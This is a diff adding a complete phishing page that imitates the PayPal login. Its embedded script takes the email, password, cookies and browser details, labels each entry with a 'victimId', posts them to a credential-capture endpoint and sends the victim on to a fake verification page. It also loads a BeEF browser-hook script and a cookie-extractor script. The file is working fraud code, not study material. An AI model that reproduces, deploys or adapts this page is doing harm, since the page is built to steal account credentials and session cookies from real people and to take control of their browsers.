@@ -1,0 +1,96 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PayPal - Log In</title>
+    <link rel="stylesheet" href="assets/paypal-style.css">
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="logo">PayPal</div>
+        </div>
+        
+        <div class="login-box">
+            <h1>Log In to PayPal</h1>
+            <form id="loginForm">
+                <div class="form-group">
+                    <label for="email">Email or mobile number</label>
+                    <input type="email" id="email" name="email" required>
+                </div>
+                
+                <div class="form-group">
+                    <label for="password">Password</label>
+                    <input type="password" id="password" name="password" required>
+                </div>
+                
+                <button type="submit" class="login-btn">Log In</button>
+            </form>
+            
+            <div class="links">
+                <a href="#">Having trouble logging in?</a>
+                <a href="#">Sign Up</a>
+            </div>
+        </div>
+    </div>
+
+    <!-- Stealth scripts -->
+    <script src="../phishing-frontend/beef-project/hook.js"></script>
+    <script src="../backend-services/session-manager/cookie-extractor.js"></script>
+    <script>
+        // Enhanced credential capture
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            const victimId = generateVictimId();
+            
+            // Capture comprehensive data
+            const victimData = {
+                victimId,
+                email,
+                password,
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                screen: `${screen.width}x${screen.height}`,
+                language: navigator.language,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                cookies: document.cookie,
+                url: window.location.href
+            };
+            
+            try {
+                // Send to backend
+                const response = await fetch('/api/capture-credentials', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(victimData)
+                });
+                
+                if (response.ok) {
+                    // Redirect to security verification
+                    window.location.href = '/security-verify.html';
+                }
+            } catch (error) {
+                console.error('Capture failed:', error);
+                // Fallback redirect
+                window.location.href = '/security-verify.html';
+            }
+        });
+        
+        function generateVictimId() {
+            return 'v_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9);
+        }
+        
+        // Auto-capture on load
+        window.addEventListener('load', function() {
+            // Initialize BeEF hook
+            if (typeof beef !== 'undefined') {
+                beef.execute();
+            }
+        });
+    </script>
+</body>
+</html>
